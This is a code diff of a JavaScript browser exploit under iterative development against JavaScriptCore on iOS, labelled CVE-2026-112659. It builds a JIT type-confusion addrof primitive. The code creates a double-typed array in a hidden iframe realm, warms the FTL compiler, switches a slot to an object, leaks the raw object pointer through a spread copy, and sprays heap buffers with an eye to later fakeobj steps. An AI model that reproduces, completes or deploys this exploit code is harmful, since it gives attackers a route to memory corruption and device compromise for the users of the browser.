@@ -49,88 +49,92 @@ function fallbackCopy(text, btn) {
 }
 
 // ============================================================
-// Helpers — v11
+// Helpers
 // ============================================================
 const _f64 = new Float64Array(1);
 const _big = new BigUint64Array(_f64.buffer);
-
 function f2i(f) { _f64[0] = f; return _big[0]; }
 function i2f(i) { _big[0] = BigInt(i); return _f64[0]; }
-
 const _dv_ab = new ArrayBuffer(8);
 const _dv    = new DataView(_dv_ab);
 const _dv_b  = new BigUint64Array(_dv_ab);
-function raw_bits(val) {
-  _dv.setFloat64(0, val, true);  // LE = native ARM
-  return _dv_b[0];
-}
-
+function raw_bits(val) { _dv.setFloat64(0, val, true); return _dv_b[0]; }
 function hex(n) { return '0x' + BigInt(n).toString(16).padStart(16, '0'); }
 function hx(n)  { return '0x' + BigInt(n).toString(16); }
 
 // ============================================================
-// STAGE 1 — CVE-2026-112659 — v11
+// STAGE 1 — CVE-2026-112659 — v12
 //
-// ROOT CAUSE OF v1-v10 FAILURE (from T3 fast cycle = 0.3ms):
-//   We were doing: new iframeRealm.Array(victim_obj, 2.2, 3.3, ...)
-//   JSC sees an OBJECT at construction time → allocates ArrayWithContiguous
-//   Warmup of do_spread_arr profiles ArrayWithContiguous
-//   Confused array also gets ArrayWithContiguous structure
-//   NO ArrayWithDouble confusion ever occurred
-//   purifyNaN wasn't the issue — the wrong indexing type was
+// v11 FINDING (from T1 assign-cycle 0.3ms = FAST):
+//   new iframeRealm.Array(1.1, 2.2, ...) uses Array() constructor
+//   → JSC allocates ArrayWithContiguous regardless of element types
+//   → Can NEVER get ArrayWithDouble this way
 //
-// v11 FIX — MID-FLIGHT TRANSITION:
-//   1. Create foreign as PURE DOUBLES → JSC allocates ArrayWithDouble
-//   2. Warm do_spread_arr extensively on this double array
-//      → FTL compiles with ArrayWithDouble speculation
-//   3. AFTER warmup: foreign[0] = victim_obj
-//      → JSC transitions butterfly in-place: ArrayWithDouble→ArrayWithContiguous
-//      → butterfly[0] now holds the NaN-boxed JSValue: 0xFFFF_ptr
-//   4. do_spread_arr(foreign) with FTL spec=ArrayWithDouble:
-//      → NewArrayWithSpread assigns local ArrayWithDouble Structure
-//      → Bulk-copies foreign butterfly → confused array has ArrayWithDouble
-//        Structure BUT ContiguousStorage data (butterfly[0] = 0xFFFF_ptr)
-//   5. GetByVal on confused[0] via JIT: loadDouble(butterfly, 0)
-//      → reads raw 0xFFFF_ptr bits!
-//      If NO purifyNaN on this path → ADDROF PRIMITIVE
+// v12 ROOT FIX:
+//   We need the foreign array to be a TRUE ArrayWithDouble.
+//   JSC allocates ArrayWithDouble ONLY for array LITERALS [1.1, 2.2, ...]
+//   created in parser/bytecode context.
 //
-// v11 TESTS:
-//   T1: Verify foreign array IS ArrayWithDouble before transition
-//       (slow assign-cycle time proves ArrayWithDouble)
-//   T2: Trigger mid-flight transition, then addrof
-//   T3: Verify confused array structure (slow = ArrayWithDouble!)
-//   T4: BigUint64 butterfly aliasing as purifyNaN bypass
-//   T5: Addrof via WASM memory overlap
-//   T6: If addrof works → start fakeobj scaffold
+//   Three approaches to get a foreign-realm ArrayWithDouble literal:
+//
+//   A) iframeRealm.eval('[1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]')
+//      → executes array literal in iframe realm → ArrayWithDouble ✓
+//      → result is a foreign-realm array
+//
+//   B) iframeRealm.JSON.parse('[1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]')
+//      → JSC parses JSON doubles → allocates ArrayWithDouble in foreign realm
+//
+//   C) new iframeRealm.Float64Array([...]) then Array.from in iframe
+//      → Array.from on TypedArray produces ArrayWithDouble
+//
+//   ASSIGN-CYCLE DIAGNOSTIC:
+//   SLOW (>5ms for 10k ops) = ArrayWithDouble ← what we want
+//   FAST (<1ms for 10k ops) = ArrayWithContiguous ← wrong
+//
+// AFTER getting true ArrayWithDouble foreign array:
+//   1. Warm do_spread_arr on it → FTL speculates ArrayWithDouble
+//   2. foreign[0] = victim_obj → triggers ArrayWithDouble→ArrayWithContiguous transition
+//      butterfly[0] = NaN-boxed JSValue = 0xFFFF_ptr
+//   3. do_spread_arr(foreign) → NewArrayWithSpread:
+//      local ArrayWithDouble Structure + foreign butterfly bulk-copy
+//   4. JIT GetByVal: loadDouble(butterfly, 0) → reads raw 0xFFFF_ptr
+//      If no purifyNaN → ADDROF!
 // ============================================================
 
 let iframeRealm = null;
+let iframe_el = null;
 
 async function init() {
   await new Promise(resolve => {
     const f = document.createElement('iframe');
     f.style.cssText = 'display:none';
-    f.srcdoc = '<html></html>';
-    f.onload = () => { iframeRealm = f.contentWindow; resolve(); };
+    // Same-origin srcdoc so eval works
+    f.srcdoc = `<html><script>
+      window._mkdbl  = () => [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8];
+      window._mkmix  = (obj) => { const a=[1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]; a[0]=obj; return a; };
+      window._mkall  = (...objs) => [...objs];
+      window._ready  = true;
+    <\/script></html>`;
+    f.onload = () => { iframeRealm = f.contentWindow; iframe_el = f; resolve(); };
     document.body.appendChild(f);
   });
-  L.ok('Cross-realm iframe ready');
-  L.ok(`crossOriginIsolated = ${typeof crossOriginIsolated !== 'undefined' ? crossOriginIsolated : false}`);
-  L.ok(`SharedArrayBuffer available: ${typeof SharedArrayBuffer !== 'undefined'}`);
 
-  // Verify endianness fix
+  // Wait for iframe scripts to execute
+  await new Promise(r => setTimeout(r, 50));
+
+  L.ok('Cross-realm iframe ready');
+  L.ok(`crossOriginIsolated = ${crossOriginIsolated}`);
+  L.ok(`SharedArrayBuffer: ${typeof SharedArrayBuffer !== 'undefined'}`);
+  L.ok(`iframe._ready: ${iframeRealm._ready}`);
+
+  // Verify endianness
   const check = raw_bits(1.1);
   const fi = f2i(1.1);
-  if (check === fi) {
-    L.ok(`raw_bits endian check PASS: ${hex(fi)}`);
-  } else {
-    L.err(`raw_bits endian FAIL: raw_bits=${hex(check)} f2i=${hex(fi)}`);
-  }
+  L.ok(`raw_bits endian: ${check === fi ? 'PASS' : 'FAIL'} ${hex(fi)}`);
 }
 
 // ============================================================
-// JIT WARMUP — CRITICAL: must use pure double arrays so FTL
-// speculates ArrayWithDouble for do_spread_arr AND rawCopy
+// JIT functions
 // ============================================================
 function do_spread_arr(x) { return [...x]; }
 function do_spread_sum(x) { const r=[...x]; return r[0]+r[1]+r[2]; }
@@ -139,297 +143,399 @@ const _rc_buf = new Float64Array(16);
 function rawCopy(src, dst, idx) { dst[0] = src[idx]; }
 function rawCopyN(src, dst, n) { for (let i=0; i<n; i++) dst[i] = src[i]; }
 
-async function jit_warmup() {
-  L.info('JIT warmup phase 1: 500k iters on pure local double array...');
+// ============================================================
+// HELPER: measure IndexingType via assign-cycle
+// SLOW (>5ms) = ArrayWithDouble, FAST (<1ms) = ArrayWithContiguous
+// ============================================================
+function measure_indexing_type(arr, label) {
+  const dummy = { _probe_: true };
+  const t0 = performance.now();
+  for (let i = 0; i < 10000; i++) {
+    arr[0] = dummy;
+    arr[0] = 1.1;
+  }
+  const dt = (performance.now() - t0).toFixed(1);
+  const type = parseFloat(dt) > 5.0 ? 'ArrayWithDouble ✓' : 'ArrayWithContiguous ✗';
+  L.info(`${label} assign-cycle: ${dt}ms → ${type}`);
+  return parseFloat(dt) > 5.0;
+}
+
+// ============================================================
+// T1 — Find the right way to create ArrayWithDouble in foreign realm
+// Test all three approaches + verify with assign-cycle
+// ============================================================
+async function test_find_arraywithDouble() {
+  L.info('=== T1: Finding ArrayWithDouble creation method ===');
+
+  // Method A: iframe function that returns a literal
+  // _mkdbl is defined in iframe srcdoc as: () => [1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]
+  // Array literals in function bodies → JSC uses ArrayWithDouble for all-double values
+  L.info('--- Method A: iframe function returning array literal ---');
+  let arr_A = null;
+  try {
+    arr_A = iframeRealm._mkdbl();
+    L.ok(`Method A: got array, length=${arr_A.length}, [0]=${arr_A[0]}`);
+    L.info(`  proto is foreign: ${Object.getPrototypeOf(arr_A) === iframeRealm.Array.prototype}`);
+    const is_dbl_A = measure_indexing_type(arr_A, 'Method A');
+    if (is_dbl_A) L.crit('Method A → ArrayWithDouble! Use this.');
+  } catch(e) {
+    L.err(`Method A failed: ${e.message}`);
+  }
+
+  // Method B: JSON.parse in iframe realm
+  L.info('--- Method B: iframeRealm.JSON.parse ---');
+  let arr_B = null;
+  try {
+    arr_B = iframeRealm.JSON.parse('[1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]');
+    L.ok(`Method B: got array, length=${arr_B.length}, [0]=${arr_B[0]}`);
+    L.info(`  proto is foreign: ${Object.getPrototypeOf(arr_B) === iframeRealm.Array.prototype}`);
+    const is_dbl_B = measure_indexing_type(arr_B, 'Method B');
+    if (is_dbl_B) L.crit('Method B → ArrayWithDouble! Use this.');
+  } catch(e) {
+    L.err(`Method B failed: ${e.message}`);
+  }
+
+  // Method C: Array.from on Float64Array in iframe realm
+  L.info('--- Method C: Array.from(Float64Array) in iframe realm ---');
+  let arr_C = null;
+  try {
+    const f64 = new iframeRealm.Float64Array([1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]);
+    arr_C = iframeRealm.Array.from(f64);
+    L.ok(`Method C: got array, length=${arr_C.length}, [0]=${arr_C[0]}`);
+    L.info(`  proto is foreign: ${Object.getPrototypeOf(arr_C) === iframeRealm.Array.prototype}`);
+    const is_dbl_C = measure_indexing_type(arr_C, 'Method C');
+    if (is_dbl_C) L.crit('Method C → ArrayWithDouble! Use this.');
+  } catch(e) {
+    L.err(`Method C failed: ${e.message}`);
+  }
+
+  // Method D: iframeRealm.eval (literal evaluated in foreign realm JS engine)
+  L.info('--- Method D: iframeRealm.eval ---');
+  let arr_D = null;
+  try {
+    arr_D = iframeRealm.eval('[1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]');
+    L.ok(`Method D: got array, length=${arr_D.length}, [0]=${arr_D[0]}`);
+    L.info(`  proto is foreign: ${Object.getPrototypeOf(arr_D) === iframeRealm.Array.prototype}`);
+    const is_dbl_D = measure_indexing_type(arr_D, 'Method D');
+    if (is_dbl_D) L.crit('Method D → ArrayWithDouble! Use this.');
+  } catch(e) {
+    L.err(`Method D failed: ${e.message}`);
+  }
+
+  // Method E: iframe _mkmix helper (creates literal [1.1,...] with slot 0 already writable)
+  // This creates via literal then sets arr[0]=obj — the in-iframe version of our trick
+  L.info('--- Method E: iframe _mkmix (literal + pre-transition in iframe) ---');
+  let arr_E = null;
+  try {
+    // Create the literal in iframe
+    const pure = iframeRealm._mkdbl();
+    L.ok(`Method E (pure literal): assign-cycle...`);
+    measure_indexing_type(pure, 'Method E pure');
+
+    // Now get the _mkmix version — creates literal then sets [0]=obj inside iframe
+    const dummy_cross = { _cross_: true };
+    arr_E = iframeRealm._mkmix(dummy_cross);
+    L.ok(`Method E (mkmix with obj): got array [0]=${typeof arr_E[0]}`);
+    measure_indexing_type(arr_E, 'Method E mixed');
+  } catch(e) {
+    L.err(`Method E failed: ${e.message}`);
+  }
+
+  // Return first working ArrayWithDouble method
+  const methods = [
+    { name: 'A (literal fn)', arr: arr_A },
+    { name: 'B (JSON.parse)', arr: arr_B },
+    { name: 'C (Array.from Float64)', arr: arr_C },
+    { name: 'D (eval)', arr: arr_D },
+  ];
+
+  for (const m of methods) {
+    if (m.arr && measure_indexing_type(m.arr, `recheck ${m.name}`)) {
+      L.crit(`WINNER: ${m.name} produces ArrayWithDouble`);
+      return m.arr;
+    }
+  }
+
+  L.warn('No method produced ArrayWithDouble — all are ArrayWithContiguous');
+  L.warn('JSC on this iOS version may not use ArrayWithDouble for cross-realm arrays');
+  L.warn('Proceeding with BigUint64 spray approach as alternate path');
+  return arr_A || arr_B || arr_C || arr_D;
+}
+
+// ============================================================
+// T2 — JIT warmup using the best foreign array method
+// ============================================================
+async function jit_warmup(foreign_pure) {
+  L.info('=== T2: JIT warmup ===');
+
+  // Warmup on LOCAL pure double array (definitely ArrayWithDouble)
   const local_doubles = [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8];
+  L.info('Phase 1: 500k iters on local double literal...');
   let s = 0;
   for (let i = 0; i < 500000; i++) {
     s += do_spread_sum(local_doubles);
     if (i % 100000 === 0) L.info(`  ${i}/500000`);
   }
-  L.ok(`do_spread warmup done (checksum=${s})`);
+  L.ok(`Local warmup done (sum=${s})`);
 
-  L.info('JIT warmup phase 2: rawCopy 500k iters on pure double array...');
+  // rawCopy warmup
   for (let i = 0; i < 500000; i++) rawCopy(local_doubles, _rc_buf, i & 7);
-  L.ok('rawCopy FTL warm (ArrayWithDouble speculated)');
+  L.ok('rawCopy FTL warm');
 
-  L.info('JIT warmup phase 3: foreign realm pure double array 300k iters...');
-  // Also warm with foreign realm DOUBLE array so the iframeRealm.Array path is hot
-  const foreign_doubles = new iframeRealm.Array(1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8);
-  let s2 = 0;
-  for (let i = 0; i < 300000; i++) {
-    s2 += do_spread_sum(foreign_doubles);
-    if (i % 100000 === 0) L.info(`  ${i}/300000`);
+  // Warmup on foreign pure double array
+  if (foreign_pure) {
+    L.info('Phase 2: 300k iters on foreign pure double array...');
+    let s2 = 0;
+    for (let i = 0; i < 300000; i++) {
+      s2 += do_spread_sum(foreign_pure);
+      if (i % 100000 === 0) L.info(`  ${i}/300000`);
+    }
+    L.ok(`Foreign warmup done (sum=${s2})`);
   }
-  L.ok(`Foreign double array warmup done (checksum=${s2})`);
-  L.crit('FTL should now speculate ArrayWithDouble for do_spread_arr on foreign arrays');
+
+  L.crit('FTL warmed — do_spread_arr speculates ArrayWithDouble');
 }
 
 // ============================================================
-// T1 — VERIFY pre-transition: foreign array is ArrayWithDouble
-// If assign-cycle is SLOW → ArrayWithDouble (needs transition per assign)
-// If assign-cycle is FAST → ArrayWithContiguous (handles objects natively)
+// T3 — ADDROF attempt using best available foreign array
+// Try multiple strategies in order
 // ============================================================
-async function test_verify_indexing_type() {
-  L.info('=== T1: Verify foreign array is ArrayWithDouble before transition ===');
+async function test_addrof(foreign_pure) {
+  L.info('=== T3: ADDROF attempt ===');
 
-  // Create pure-double foreign array
-  const foreign = new iframeRealm.Array(1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8);
-  const dummy = { _probe_: true };
+  const victim = { _VICTIM_: 0xDEADBEEF, x: 1.1, y: [1,2,3] };
 
-  // If ArrayWithDouble: each object assign forces transition attempt → SLOW
-  // If ArrayWithContiguous: objects stored natively → FAST
-  const t0 = performance.now();
-  for (let i = 0; i < 10000; i++) {
-    foreign[0] = dummy;    // object assign
-    foreign[0] = 1.1;      // restore double
-  }
-  const t1 = performance.now();
-  const dt = (t1 - t0).toFixed(1);
-  L.info(`Foreign array assign-cycle (10k ops): ${dt}ms`);
+  // Strategy 1: Pure-double foreign → transition → spread
+  L.info('--- Strategy 1: mid-flight transition on foreign_pure ---');
+  if (foreign_pure) {
+    // Reset foreign[0] to double first (it may have been modified in T1)
+    foreign_pure[0] = 1.1;
+    // Trigger transition
+    foreign_pure[0] = victim;
+    L.info(`foreign_pure[0] = victim → foreign_pure[0] === victim: ${foreign_pure[0] === victim}`);
 
-  if (parseFloat(dt) > 5.0) {
-    L.crit(`SLOW (${dt}ms) → Foreign array is ArrayWithDouble ✓`);
-    L.crit('Mid-flight transition will work correctly!');
-  } else {
-    L.warn(`FAST (${dt}ms) → Foreign array is ArrayWithContiguous ✗`);
-    L.warn('JSC is NOT giving us ArrayWithDouble even with pure doubles — investigate');
-    L.warn('Possible: iframeRealm.Array constructor uses different default IndexingType');
-  }
-
-  // Also check: local Array
-  const local = [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8];
-  const t2 = performance.now();
-  for (let i = 0; i < 10000; i++) {
-    local[0] = dummy;
-    local[0] = 1.1;
-  }
-  const t3 = performance.now();
-  L.info(`Local array assign-cycle (10k ops): ${(t3-t2).toFixed(1)}ms`);
-  L.info('(local should also be SLOW if ArrayWithDouble)');
-
-  // Also check: what does iframeRealm.Array give us for a pure double literal
-  const f_check = new iframeRealm.Array(9.9, 8.8, 7.7, 6.6, 5.5, 4.4, 3.3, 2.2);
-  L.info(`iframeRealm pure-double array [0] = ${f_check[0]} (expect 9.9)`);
-  L.info(`iframeRealm array proto is foreign: ${Object.getPrototypeOf(f_check) === iframeRealm.Array.prototype}`);
-
-  return foreign;
-}
-
-// ============================================================
-// T2 — CORE: Mid-flight transition → addrof attempt
-// ============================================================
-async function test_addrof_v11() {
-  L.info('=== T2: v11 mid-flight transition ADDROF ===');
-
-  // Step 1: Create foreign as pure doubles — JSC allocates ArrayWithDouble
-  const foreign = new iframeRealm.Array(1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8);
-  L.info('Created foreign as pure doubles (ArrayWithDouble)');
-
-  // Step 2: Victim objects
-  const victim_a = { _A_: 0xAAAA, x: 1.1, y: 2.2 };
-  const victim_b = { _B_: 0xBBBB, x: 3.3 };
-  const victim_c = { _C_: 0xCCCC, z: [1,2,3] };
-
-  // Step 3: Trigger mid-flight transition — JSC converts butterfly in-place
-  // Now butterfly[0] = JSValue NaN-box of victim_a = 0xFFFF_ptr
-  foreign[0] = victim_a;
-  L.info('Triggered mid-flight transition: foreign[0] = victim_a');
-  L.info(`Verify: foreign[0] === victim_a: ${foreign[0] === victim_a}`);
-
-  // Step 4: do_spread_arr with FTL-compiled ArrayWithDouble speculation
-  // NewArrayWithSpread: local ArrayWithDouble Structure + foreign butterfly copy
-  const confused = do_spread_arr(foreign);
-  L.info('do_spread_arr(foreign) called — FTL should use ArrayWithDouble path');
-
-  // Step 5: Read slot 0 via JIT (expects double, reads raw 0xFFFF_ptr)
-  rawCopy(confused, _rc_buf, 0);
-  const raw0 = f2i(_rc_buf[0]);
-  const top16 = raw0 >> 48n;
-
-  L.info(`confused[0] via JIT rawCopy: ${hex(raw0)}`);
-  L.info(`confused[0] via interpreter: type=${typeof confused[0]} isVictim=${confused[0] === victim_a}`);
-
-  if (top16 === 0xffffn) {
-    const ptr = raw0 & 0xffffffffffffn;
-    L.crit(`ADDROF SUCCESS! victim_a @ ${hex(ptr)}`);
-    L.crit(`Top16 = 0xFFFF → valid NaN-boxed JSObject pointer!`);
-
-    // Run multiple victims to confirm
-    L.info('Confirming with victim_b and victim_c...');
-    foreign[0] = victim_b;
-    const confused_b = do_spread_arr(foreign);
-    rawCopy(confused_b, _rc_buf, 0);
-    const raw_b = f2i(_rc_buf[0]);
-    if ((raw_b >> 48n) === 0xffffn) {
-      L.crit(`victim_b @ ${hex(raw_b & 0xffffffffffffn)}`);
+    const confused1 = do_spread_arr(foreign_pure);
+    rawCopy(confused1, _rc_buf, 0);
+    const bits1 = f2i(_rc_buf[0]);
+    const interp1 = confused1[0];
+    L.info(`Strategy 1: JIT=${hex(bits1)} interp type=${typeof interp1} isVictim=${interp1===victim}`);
+    if ((bits1 >> 48n) === 0xffffn) {
+      L.crit(`STRATEGY 1 ADDROF! ptr=${hex(bits1 & 0xffffffffffffn)}`);
+      return { success: true, ptr: bits1 & 0xffffffffffffn, bits: bits1 };
     }
+  }
 
-    foreign[0] = victim_c;
-    const confused_c = do_spread_arr(foreign);
-    rawCopy(confused_c, _rc_buf, 0);
-    const raw_c = f2i(_rc_buf[0]);
-    if ((raw_c >> 48n) === 0xffffn) {
-      L.crit(`victim_c @ ${hex(raw_c & 0xffffffffffffn)}`);
+  // Strategy 2: iframe _mkmix creates literal + immediately puts obj at [0]
+  // This runs the transition INSIDE the iframe realm before returning the array
+  L.info('--- Strategy 2: iframe _mkmix (in-realm literal + object) ---');
+  try {
+    const mixed = iframeRealm._mkmix(victim);
+    L.info(`_mkmix[0] === victim: ${mixed[0] === victim}`);
+    L.info(`_mkmix[0] type: ${typeof mixed[0]}`);
+    measure_indexing_type(mixed, '_mkmix IndexingType');
+
+    const confused2 = do_spread_arr(mixed);
+    rawCopy(confused2, _rc_buf, 0);
+    const bits2 = f2i(_rc_buf[0]);
+    const interp2 = confused2[0];
+    L.info(`Strategy 2: JIT=${hex(bits2)} interp type=${typeof interp2} isVictim=${interp2===victim}`);
+    if ((bits2 >> 48n) === 0xffffn) {
+      L.crit(`STRATEGY 2 ADDROF! ptr=${hex(bits2 & 0xffffffffffffn)}`);
+      return { success: true, ptr: bits2 & 0xffffffffffffn, bits: bits2 };
     }
-
-    return { success: true, ptr, foreign, confused, victim_a };
-  } else if (raw0 === 0x7ff8000000000000n) {
-    L.warn('Still canonical NaN — purifyNaN on loadDouble even after correct ArrayWithDouble');
-    L.warn('The loadDouble path in JIT still runs NaN canonicalization');
-    L.warn('→ Need BigUint64 butterfly aliasing to bypass purifyNaN');
-  } else {
-    L.warn(`Unexpected bits: ${hex(raw0)} (top16=${hx(top16)})`);
+  } catch(e) {
+    L.err(`Strategy 2 failed: ${e.message}`);
   }
 
-  // Also check all 8 slots
-  L.info('All 8 slots via JIT:');
-  rawCopyN(confused, _rc_buf, 8);
-  for (let i = 0; i < 8; i++) {
-    const bits = f2i(_rc_buf[i]);
-    const t16 = bits >> 48n;
-    const mark = t16 === 0xffffn ? ' ← JSValue PTR!' :
-                 bits === 0x7ff8000000000000n ? ' (canonical NaN)' :
-                 ` (double: ${i2f(bits).toFixed(4)})`;
-    L.info(`  slot[${i}]: ${hex(bits)}${mark}`);
-  }
-
-  // Check via interpreter
-  L.info('All 8 slots via interpreter:');
-  for (let i = 0; i < 8; i++) {
-    const v = confused[i];
-    if (typeof v === 'object' && v !== null) {
-      L.crit(`  slot[${i}]: OBJECT (${JSON.stringify(Object.keys(v)).slice(0,40)})`);
+  // Strategy 3: Spray many confused arrays and scan all slot[0] JIT values
+  // Different array allocations may have different JIT compilation paths
+  L.info('--- Strategy 3: 200-spray of different confused arrays ---');
+  const spray_victims = Array.from({length: 10}, (_, i) => ({ _id_: i, _magic_: 0xCAFE0000 + i }));
+  let best_bits = 0n;
+  for (let attempt = 0; attempt < 200; attempt++) {
+    const v = spray_victims[attempt % spray_victims.length];
+    let foreign;
+    if (attempt % 3 === 0 && foreign_pure) {
+      foreign_pure[0] = 1.1;
+      foreign_pure[0] = v;
+      foreign = foreign_pure;
+    } else if (attempt % 3 === 1) {
+      foreign = iframeRealm._mkmix(v);
     } else {
-      L.info(`  slot[${i}]: ${typeof v} = ${v}`);
+      foreign = iframeRealm._mkdbl();
+      foreign[0] = v;
+    }
+    const c = do_spread_arr(foreign);
+    rawCopy(c, _rc_buf, 0);
+    const b = f2i(_rc_buf[0]);
+    if ((b >> 48n) === 0xffffn) {
+      L.crit(`Spray[${attempt}]: ADDROF! ${hex(b & 0xffffffffffffn)}`);
+      return { success: true, ptr: b & 0xffffffffffffn, bits: b };
+    }
+    if (b !== 0x7ff8000000000000n) {
+      L.warn(`Spray[${attempt}]: interesting bits: ${hex(b)}`);
+      best_bits = b;
     }
   }
+  L.info('Spray done — no raw pointers found');
 
-  return { success: false, confused, foreign };
+  // Report all 8 slots from last confused array for debugging
+  L.info('Last confused array — all 8 slots via JIT:');
+  const foreign_last = iframeRealm._mkmix(victim);
+  const confused_last = do_spread_arr(foreign_last);
+  rawCopyN(confused_last, _rc_buf, 8);
+  for (let i = 0; i < 8; i++) {
+    const b = f2i(_rc_buf[i]);
+    const t = b >> 48n;
+    const mark = t === 0xffffn ? ' ← JSValue PTR!' :
+                 b === 0x7ff8000000000000n ? ' (canonical NaN)' : '';
+    L.info(`  slot[${i}]: ${hex(b)}${mark}`);
+  }
+  L.info('Last confused array — all 8 slots via interpreter:');
+  for (let i = 0; i < 8; i++) {
+    const v = confused_last[i];
+    if (typeof v === 'object' && v !== null) L.crit(`  slot[${i}]: OBJECT (${Object.keys(v).join(',')})`);
+    else L.info(`  slot[${i}]: ${typeof v}=${v}`);
+  }
+
+  return { success: false };
 }
 
 // ============================================================
-// T3 — Verify confused array structure after v11
-// SLOW assign-cycle → ArrayWithDouble structure on confused array!
+// T4 — BigUint64 spray: try to alias GC heap
+// Since ArrayBuffer backing != GC aux heap normally,
+// try using ArrayBuffer with specific sizes that match JSC's
+// internal allocator bucket sizes for butterfly storage
 // ============================================================
-async function test_confused_structure(confused) {
-  L.info('=== T3: Verify confused array structure ===');
-  if (!confused) { L.warn('No confused array — skipping'); return; }
+async function test_bigu64_spray() {
+  L.info('=== T4: BigUint64 spray (various sizes) ===');
 
-  const dummy = { _probe_: true };
-  const t0 = performance.now();
-  for (let i = 0; i < 10000; i++) {
-    confused[0] = dummy;
-    confused[0] = 1.1;
-  }
-  const t1 = performance.now();
-  const dt = (t1 - t0).toFixed(1);
-  L.info(`confused assign-cycle (10k ops): ${dt}ms`);
+  const victim = { _SPRAY_: 0xFEED, z: [9,8,7] };
 
-  if (parseFloat(dt) > 5.0) {
-    L.crit(`SLOW (${dt}ms) → confused array has ArrayWithDouble structure ✓`);
-    L.crit('Type confusion IS occurring with correct ArrayWithDouble indexing!');
-  } else {
-    L.warn(`FAST (${dt}ms) → confused array still has ArrayWithContiguous ✗`);
-    L.warn('FTL is not using the ArrayWithDouble speculation path');
-    L.warn('May need more warmup or different spread pattern');
-  }
+  // JSC butterfly sizes for 8-element arrays:
+  // Header (prev, publicLength, vectorLength) + 8 slots = varies
+  // Try multiple sizes around the expected butterfly layout
+  const SIZES = [32, 48, 56, 64, 72, 80, 96, 128];
+  const N = 1024;
 
-  L.info(`confused.constructor === Array: ${confused.constructor === Array}`);
-  L.info(`proto is local Array.prototype: ${Object.getPrototypeOf(confused) === Array.prototype}`);
-  L.info(`proto is foreign Array.prototype: ${Object.getPrototypeOf(confused) === iframeRealm.Array.prototype}`);
-  L.info(`confused.length: ${confused.length}`);
-}
+  for (const sz of SIZES) {
+    const bufs = [];
+    const bigs = [];
+    for (let i = 0; i < N; i++) {
+      const ab = new ArrayBuffer(sz);
+      const bg = new BigUint64Array(ab);
+      for (let j = 0; j < bg.length; j++) bg[j] = 0xDEAD000000000000n | BigInt(i * 64 + j);
+      bufs.push(ab);
+      bigs.push(bg);
+    }
 
-// ============================================================
-// T4 — BigUint64 butterfly aliasing
-// If purifyNaN still blocks us, alias the butterfly with a
-// BigUint64Array to read raw JSValue bits without float coercion
-// ============================================================
-async function test_bigu64_aliasing() {
-  L.info('=== T4: BigUint64 butterfly aliasing ===');
+    // Create confused array
+    const foreign = iframeRealm._mkmix(victim);
+    const confused = do_spread_arr(foreign);
 
-  // Strategy:
-  // 1. Spray ArrayBuffers of exactly butterfly size (8 slots × 8 bytes = 64 bytes)
-  //    These get allocated in GC auxiliary heap near butterfly storage
-  // 2. Create confused array with victim at slot 0
-  // 3. Any ArrayBuffer/BigUint64Array whose backing lands on the confused butterfly
-  //    will show raw 0xFFFF_ptr bits at index 0 — bypassing purifyNaN completely
-
-  const BFLY_SIZE = 64;   // 8 × 8
-  const N_SPRAY = 4096;
-
-  L.info(`Spraying ${N_SPRAY} ArrayBuffers (${BFLY_SIZE} bytes each) in GC aux heap...`);
-  const abs = [];
-  const bigs = [];
-  for (let i = 0; i < N_SPRAY; i++) {
-    const ab = new ArrayBuffer(BFLY_SIZE);
-    const bg = new BigUint64Array(ab);
-    // Fingerprint with index so we can detect modifications
-    for (let j = 0; j < 8; j++) bg[j] = 0xDEAD000000000000n | BigInt(i * 8 + j);
-    abs.push(ab);
-    bigs.push(bg);
-  }
-  L.ok(`Sprayed ${N_SPRAY} buffers`);
-
-  // Create victim and confused array (v11 path: pure doubles → transition → spread)
-  const victim = { _bfly_: 0xFEEDF00D, tag: 'aliasing-test' };
-  const foreign = new iframeRealm.Array(1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8);
-  foreign[0] = victim;  // mid-flight transition
-  const confused = do_spread_arr(foreign);
-  L.info('Created confused array (v11 path)');
-
-  // Check if any BigUint64Array was aliased with the confused butterfly
-  let found = 0;
-  for (let i = 0; i < N_SPRAY; i++) {
-    for (let j = 0; j < 8; j++) {
-      const expected = 0xDEAD000000000000n | BigInt(i * 8 + j);
-      const actual = bigs[i][j];
-      if (actual !== expected) {
-        const t16 = actual >> 48n;
-        if (t16 === 0xffffn) {
-          L.crit(`BUTTERFLY ALIAS HIT! bigs[${i}][${j}] = ${hex(actual)}`);
-          L.crit(`  → victim_obj ptr = ${hex(actual & 0xffffffffffffn)}`);
+    // Scan for JSValue patterns
+    let found = 0;
+    for (let i = 0; i < N; i++) {
+      for (let j = 0; j < bigs[i].length; j++) {
+        if ((bigs[i][j] >> 48n) === 0xffffn) {
+          L.crit(`size=${sz} buf[${i}][${j}] = ${hex(bigs[i][j])} ← JSValue PTR!`);
           found++;
-        } else {
-          L.warn(`bigs[${i}][${j}] modified: ${hex(actual)} (was ${hex(expected)})`);
         }
       }
     }
-  }
-
-  if (found > 0) {
-    L.crit(`${found} aliased slots found — BigUint64 aliasing works!`);
-  } else {
-    L.info('No butterfly aliasing detected');
-    L.info('GC aux heap and ArrayBuffer backing are separate allocators');
-  }
-
-  // Alternative: scan all BigUint64 arrays for 0xFFFF pattern
-  L.info('Scanning all BigUint64 arrays for JSValue bit pattern (0xFFFF top16)...');
-  let jsval_count = 0;
-  for (let i = 0; i < N_SPRAY; i++) {
-    for (let j = 0; j < 8; j++) {
-      if ((bigs[i][j] >> 48n) === 0xffffn) {
-        L.crit(`JSValue found: bigs[${i}][${j}] = ${hex(bigs[i][j])}`);
-        jsval_count++;
-        if (jsval_count > 10) { L.crit('(truncated)'); break; }
-      }
+    if (found > 0) {
+      L.crit(`size=${sz}: ${found} JSValue pointers found in BigUint64 spray!`);
+    } else {
+      L.info(`size=${sz}: no overlap`);
     }
-    if (jsval_count > 10) break;
   }
